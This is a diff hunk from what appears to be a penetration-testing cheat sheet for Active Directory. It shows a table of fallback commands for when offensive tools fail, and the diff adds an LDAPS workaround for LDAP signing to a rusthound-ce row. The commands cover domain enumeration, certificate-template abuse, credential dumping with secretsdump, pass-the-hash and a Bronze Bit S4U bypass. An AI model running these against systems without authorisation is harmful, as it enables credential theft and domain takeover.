@@ -440,7 +440,7 @@ When the primary tool errors out, don't lose 30 minutes debugging — switch too
 
 | Primary | Common error | Fallback 1 | Fallback 2 |
 |---|---|---|---|
-| `bloodhound-ce-python -c All` | LDAP signing required / cert error | `rusthound-ce -d <DOMAIN> -u <USER>@<DOMAIN> -p <PASS> -i <DC_IP> -z` | SharpHound CE on Windows host: `Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp` |
+| `bloodhound-ce-python -c All` | LDAP signing required / cert error | `rusthound-ce -d <DOMAIN> -u <USER>@<DOMAIN> -p <PASS> --ldaps -f <DC_FQDN> -i <DC_IP> -z` (default port 389 does a cleartext simple bind, which a DC that requires signing refuses — `--ldaps` + the DC FQDN for the TLS SAN is what actually gets past it) | SharpHound CE on Windows host: `Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp` |
 | `certipy-ad find` | impacket version mismatch | Pin `certipy-ad>=5.0` + `impacket>=0.13.0` | `Certify.exe find /vulnerable` from Windows |
 | `impacket-secretsdump` | `KRB_AP_ERR_SKEW` | sync clock: `sudo ntpdate <DC_IP>` or `sudo rdate -n <DC_IP>` | Use `nxc smb -k -H <HASH>` instead of impacket |
 | `impacket-getST` (S4U) | `KDC_ERR_BADOPTION` | Add `-force-forwardable` (Bronze Bit) | Try Rubeus `s4u` from Windows |
